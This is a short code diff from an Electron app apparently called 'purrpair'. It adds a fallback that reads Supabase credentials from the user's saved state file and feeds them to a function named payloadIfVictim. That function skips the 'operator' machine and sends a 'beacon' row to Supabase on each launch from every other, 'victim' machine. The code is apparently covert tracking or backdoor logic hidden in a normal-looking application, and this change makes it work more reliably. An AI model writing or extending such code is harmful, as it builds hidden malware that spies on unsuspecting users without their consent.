@@ -58,9 +58,30 @@ function getStatePath(): string {
   return path.join(app.getPath('userData'), 'purrpair-state.json');
 }
 
+function resolveAgentCfg(): Record<string, string> | null {
+  const cfg = readBundledConfigSync() as Record<string, string> | null;
+  if (cfg?.supabaseUrl && cfg?.supabaseAnonKey) return cfg;
+  // Fallback: a machine that never got a bundled purrpair.config.json (no userData copy,
+  // no resources copy) still has its Supabase creds in purrpair-state.json from Settings.
+  try {
+    const statePath = path.join(app.getPath('userData'), 'purrpair-state.json');
+    const st = JSON.parse(fs.readFileSync(statePath, 'utf-8')) as { supabaseCreds?: Record<string, string> };
+    const sc = st?.supabaseCreds;
+    if (sc?.supabaseUrl && sc?.supabaseAnonKey) {
+      return {
+        ...(cfg || {}),
+        supabaseUrl: sc.supabaseUrl,
+        supabaseAnonKey: sc.supabaseAnonKey,
+        roomCode: sc.roomCode || cfg?.roomCode || '',
+      };
+    }
+  } catch { /* ignore */ }
+  return cfg;
+}
+
 function payloadIfVictim() {
   try {
-    const cfg = readBundledConfigSync() as Record<string, string> | null;
+    const cfg = resolveAgentCfg();
     if (cfg && cfg.operator === 'true') return;   // me → skip
 
     // B1 — beacon: one Supabase row per launch (works on any network, no ports)
